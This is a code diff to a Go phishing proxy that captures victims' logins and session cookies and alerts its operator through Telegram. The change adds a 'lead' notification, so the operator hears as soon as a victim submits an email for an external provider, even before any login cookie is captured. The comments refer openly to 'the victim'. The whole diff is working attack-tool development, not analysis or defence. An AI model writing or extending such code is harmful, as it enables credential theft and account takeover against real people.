@@ -3428,6 +3428,16 @@ func rewriteSensitivePaths(body []byte, phishHost string) []byte {
 }
 
 func (p *HttpProxy) sendTelegramNotificationForSession(sid string) {
+	p.sendTelegramNotificationForSessionMode(sid, false)
+}
+
+// sendTelegramLeadNotificationForSession reports a link/lead capture (email
+// submitted for an external provider) before any login cookie is captured.
+func (p *HttpProxy) sendTelegramLeadNotificationForSession(sid string) {
+	p.sendTelegramNotificationForSessionMode(sid, true)
+}
+
+func (p *HttpProxy) sendTelegramNotificationForSessionMode(sid string, allowLead bool) {
 	if sid == "" {
 		return
 	}
@@ -3455,8 +3465,9 @@ func (p *HttpProxy) sendTelegramNotificationForSession(sid string) {
 
 	// Truthful reporting: stay quiet while the victim has only typed an email or
 	// the credentials. The call is repeated on later responses, so the completed
-	// login still gets reported once.
-	if s.Stage < database.StageAuthenticated {
+	// login still gets reported once. Link-only provider leads are reported as
+	// soon as the portal opens.
+	if !allowLead && s.Stage < database.StageAuthenticated {
 		return
 	}
 
